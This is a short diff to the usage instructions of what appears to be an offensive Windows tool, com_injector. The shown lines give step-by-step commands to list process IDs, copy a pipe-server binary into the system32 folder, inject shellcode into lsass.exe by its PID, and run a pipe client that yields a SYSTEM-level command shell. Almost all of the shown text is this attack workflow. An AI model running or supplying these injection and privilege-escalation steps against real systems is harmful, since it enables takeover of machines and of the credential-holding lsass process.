@@ -5,13 +5,13 @@
 List Pids for inject:<br>
 com_injector.exe -l<br>
 lsass.exe pid 902<br>
-```
 <br>
-```
+copy pipe server to system path for easy and quick run in shellcode.<br>
+copy cps.exe %SystemRoot%\system32\cps.exe<br>
 Injection to lsass.exe pid 902 shellcode cps.bin will run %SystemRoot%\system32\cps.exe - it's pipe server for run cmd.exe<br>
 com_injector.exe 902 -s c:\temp\cps.bin<br>
 For SYSTEM ELEVATED process run cpc.exe - it's pipe client<br>
-cpc.exe<br>
+c:\temp\cpc.exe<br>
 ```
 <br>
 ```
